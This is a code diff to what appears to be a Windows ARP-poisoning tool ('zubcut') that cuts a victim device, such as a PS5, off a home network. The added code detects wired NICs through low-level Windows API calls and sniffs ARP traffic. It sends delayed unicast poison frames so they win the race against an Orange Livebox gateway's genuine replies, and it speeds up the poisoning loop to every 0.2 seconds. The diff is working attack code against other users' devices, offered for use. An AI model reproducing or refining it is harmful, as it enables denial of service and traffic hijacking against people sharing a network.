@@ -466,6 +466,89 @@ def disable_ip_forwarding(
     )
 
 
+def _name_blocks_wired_lan(name: str) -> bool:
+    """Wi-Fi, hotspot, Bluetooth, and virtual NICs stay on the broadcast path.
+
+    A friendly name that merely contains "ethernet" is not a wired NIC.
+    ``vEthernet`` is IfType 6 and must not take the Livebox path.
+    """
+    folded = str(name or '').strip().casefold()
+    if not folded or folded == 'null':
+        return True
+    blocked = (
+        'wi-fi',
+        'wifi',
+        'wlan',
+        'wireless',
+        '802.11',
+        'bluetooth',
+        'vethernet',
+        'hyper-v',
+        'virtual',
+        'local area connection',
+        'connexion au réseau local',
+        'hotspot',
+        'loopback',
+        'tailscale',
+        'vpn',
+    )
+    return any(token in folded for token in blocked)
+
+
+def _iftype_for_friendly_name(name: str) -> int:
+    """Windows IfType for this friendly name. 0 when the lookup fails.
+
+    6 is Ethernet. 71 is 802.11. A miss must stay 0 so Kill keeps the
+    gateway broadcasts. 32-bit offsets differ; do not guess them.
+    """
+    if not sys.platform.startswith('win'):
+        return 0
+    want = str(name or '').strip().casefold()
+    if not want or want == 'null':
+        return 0
+    try:
+        import ctypes
+        from ctypes import wintypes
+
+        if ctypes.sizeof(ctypes.c_void_p) != 8:
+            return 0
+        size = wintypes.ULONG(16 * 1024)
+        buf = None
+        rc = -1
+        for _ in range(3):
+            buf = ctypes.create_string_buffer(size.value)
+            rc = ctypes.WinDLL('iphlpapi').GetAdaptersAddresses(
+                0,
+                0x0010,
+                None,
+                ctypes.cast(buf, ctypes.c_void_p),
+                ctypes.byref(size),
+            )
+            if rc == 0:
+                break
+            if rc != 111:
+                return 0
+        if rc != 0 or buf is None:
+            return 0
+        addr = ctypes.addressof(buf)
+        for _ in range(64):
+            if not addr:
+                break
+            nxt = ctypes.c_void_p.from_address(addr + 8).value or 0
+            name_p = ctypes.c_void_p.from_address(addr + 72).value or 0
+            iftype = int(ctypes.c_uint32.from_address(addr + 100).value)
+            if name_p:
+                friendly = str(ctypes.wstring_at(name_p) or '').strip().casefold()
+                if friendly == want:
+                    return iftype
+            if not nxt:
+                break
+            addr = int(nxt)
+    except Exception:
+        return 0
+    return 0
+
+
 def _lan_kill_priority_only() -> bool:
     """True when Clumsy SoftAP may need other-NIC forwarding left alone."""
     try:
@@ -723,6 +806,7 @@ class Killer:
         prev_router = dict(self.router) if isinstance(self.router, dict) else {}
         prev_router_ip = str(prev_router.get('ip') or '').strip()
         prev_router_mac = prev_router.get('mac')
+        self._iftype_seen = None
         self.iface = target
         self._close_socket()
         guid = self.iface.guid if getattr(self.iface, 'guid', None) else self.iface.name
@@ -1115,6 +1199,18 @@ class Killer:
             seq,
             aggressive=bool(aggressive),
         )
+        if not ics_mode and self._wired_lan_pc():
+            snap = {'ip': victim.get('ip'), 'mac': mac}
+            try:
+                threading.Thread(
+                    target=safe_daemon_target(
+                        self._contest_router_arp, snap, str(mac), int(seq)
+                    ),
+                    name='zubcut-wired-arp-contest',
+                    daemon=True,
+                ).start()
+            except Exception:
+                pass
         if not ics_mode and traffic_cut:
             self._apply_traffic_cut_sync(victim)
         if not ics_mode:
@@ -1319,8 +1415,142 @@ class Killer:
         except Exception:
             pass
 
+    def _transmit_iftype(self) -> int:
+        """Bound NIC's IfType. ``_iftype`` is the test pin; unset queries Windows."""
+        if hasattr(self, '_iftype'):
+            try:
+                return int(getattr(self, '_iftype') or 0)
+            except Exception:
+                return 0
+        cached = getattr(self, '_iftype_seen', None)
+        if cached is not None:
+            return int(cached)
+        kind = _iftype_for_friendly_name(
+            str(getattr(getattr(self, 'iface', None), 'name', '') or '')
+        )
+        self._iftype_seen = int(kind)
+        return int(kind)
+
+    def _wired_lan_pc(self) -> bool:
+        """True only when this transmit NIC is real 802.3 (IfType 6).
+
+        Unknown IfType keeps broadcasts. Wi-Fi and virtual names keep them
+        even if a caller pins IfType 6. The word "ethernet" is not a signal.
+        """
+        name = str(getattr(getattr(self, 'iface', None), 'name', '') or '')
+        if _name_blocks_wired_lan(name):
+            return False
+        return self._transmit_iftype() == 6
+
+    def _wired_arp_needs_followup(self, arp, victim_ip: str, router_ip: str, our_mac: str) -> bool:
+        """Livebox who-has or a real gateway reply that just beat our unicast."""
+        try:
+            hwsrc = good_mac(getattr(arp, 'hwsrc', '') or '')
+            psrc = str(getattr(arp, 'psrc', '') or '').strip()
+            pdst = str(getattr(arp, 'pdst', '') or '').strip()
+            op = int(getattr(arp, 'op', 0) or 0)
+        except Exception:
+            return False
+        ours = good_mac(our_mac)
+        if ours and hwsrc == ours:
+            return False
+        victim_ip = str(victim_ip or '').strip()
+        router_ip = str(router_ip or '').strip()
+        if not victim_ip or not router_ip:
+            return False
+        if op == 1 and pdst == router_ip and psrc == victim_ip:
+            return True
+        if op == 1 and pdst == victim_ip and psrc == router_ip:
+            return True
+        router_mac = good_mac((self.router or {}).get('mac') or '')
+        if (
+            op == 2
+            and psrc == router_ip
+            and pdst == victim_ip
+            and router_mac
+            and hwsrc == router_mac
+        ):
+            return True
+        return False
+
+    def _schedule_wired_followup(self, victim, mac: str, seq: int) -> None:
+        """Arm 30/80/160 ms unicast claims. Do not send on the sniffer thread."""
+        now = monotonic()
+        pending = getattr(self, '_wired_follow_at', None)
+        if not isinstance(pending, dict):
+            pending = {}
+            self._wired_follow_at = pending
+        if now - float(pending.get(mac, 0.0) or 0.0) < 0.02:
+            return
+        pending[mac] = now
+        for delay in (0.03, 0.08, 0.16):
+            timer = threading.Timer(
+                delay,
+                self._send_wired_followup,
+                args=(victim, mac, seq),
+            )
+            timer.daemon = True
+            timer.start()
+
+    def _send_wired_followup(self, victim, mac: str, seq: int) -> None:
+        if str(mac) not in self.killed or int(self._op_seq.get(mac, 0) or 0) != int(seq):
+            return
+        if not self._wired_lan_pc():
+            return
+        for frame in self._poison_frames(victim):
+            if str(mac) not in self.killed or int(self._op_seq.get(mac, 0) or 0) != int(seq):
+                return
+            self._send_packet(frame)
+
+    def _contest_router_arp(self, victim, mac: str, seq: int) -> None:
+        """On a confirmed wired NIC, answer after the Livebox so we are last.
+
+        An immediate unicast loses: the gateway replies in about a millisecond
+        and the switch does not deliver that reply to the other cable. Wait,
+        then send request and reply both ways. Nothing here is a broadcast.
+        """
+        from scapy.all import sniff
+
+        router_ip = str((self.router or {}).get('ip') or '').strip()
+        victim_ip = str((victim or {}).get('ip') or '').strip()
+        mac = str(mac or '')
+        if not router_ip or not victim_ip or not mac:
+            return
+        tokens = self._iface_l2_tokens()
+        if not tokens:
+            return
+        our = self._poison_hwsrc()
+
+        def _due() -> bool:
+            return mac in self.killed and int(self._op_seq.get(mac, 0) or 0) == int(seq)
+
+        def _on(pkt) -> None:
+            if not _due():
+                return
+            arp = pkt.getlayer(ARP) if hasattr(pkt, 'getlayer') else None
+            if arp is None:
+                return
+            if not self._wired_arp_needs_followup(arp, victim_ip, router_ip, our):
+                return
+            self._schedule_wired_followup(victim, mac, seq)
+
+        while _due():
+            try:
+                sniff(
+                    iface=tokens[0],
+                    filter='arp',
+                    prn=_on,
+                    store=0,
+                    timeout=1,
+                    stop_filter=lambda _pkt: not _due(),
+                )
+            except Exception:
+                if not _due():
+                    return
+                sleep(0.2)
+
     def _poison_frames(self, victim):
-        """Unicast ARP poison, plus victim-targeted broadcast on every NIC.
+        """Unicast ARP poison, plus victim-targeted broadcast on a non-wired NIC.
 
         Send both ARP *request* (op=1) and *reply* (op=2) unicast to the
         victim and router. Many stacks ignore unsolicited unicast replies but
@@ -1328,12 +1558,16 @@ class Killer:
         too weak after broadcast removal.
 
         Victim-targeted L2 broadcast copies (pdst/hwdst still this victim only
-        — not a GARP) go out even when this PC is wired. Wi‑Fi isolation drops
-        STA unicast, so a console on the main router only hears these. A wired
-        gateway that keeps answering for its own IP (Orange Livebox) puts the
-        real MAC back over unicast the same way: the PS5 never stays on this
-        PC, party stays up, and the forwarder never sees a red chain. Do not
-        gate these copies on Wi‑Fi.
+        — not a GARP) stay on every NIC that is not confirmed 802.3. Wi‑Fi
+        isolation drops STA unicast, so a console on the main router only
+        hears these. Do not gate them on the word "ethernet" or on a Wi‑Fi
+        flag. Unknown IfType keeps them.
+
+        A confirmed IfType-6 NIC (Orange Livebox: PC and PS5 both cabled)
+        skips those gateway broadcasts. The switch floods them to every port
+        and the house stays down for minutes, while the Livebox's own reply
+        still wins the unicast race. That NIC holds with unicast plus a
+        delayed follow-up instead.
         """
         src = self._poison_hwsrc()
         # Victim: "router is at PC MAC"
@@ -1376,6 +1610,8 @@ class Killer:
             to_router_req,
             to_router_reply,
         ]
+        if self._wired_lan_pc():
+            return frames
         bcast = 'ff:ff:ff:ff:ff:ff'
         frames.extend(
             [
@@ -2067,9 +2303,14 @@ class Killer:
                 sleep(warmup_gap)
                 continue
             # Sleep in short slices so OFF takes effect quickly (avoid UI/backend desync feel).
-            # Steady poison stays at least 1s apart. A 50ms loop reflects our
-            # own ARP back onto this PC and black-holes its IPv4 for the whole run.
-            total_wait = max(1.0, float(wait_after))
+            # Steady poison stays at least 1s apart on Wi-Fi. A 50ms loop
+            # reflects our own ARP back onto this PC and black-holes its IPv4.
+            # A confirmed wired NIC is not reflected that way, so unicast can
+            # repeat fast enough to stay ahead of a Livebox that answers itself.
+            if self._wired_lan_pc():
+                total_wait = 0.2
+            else:
+                total_wait = max(1.0, float(wait_after))
             slept = 0.0
             step = 0.05
             while slept < total_wait:
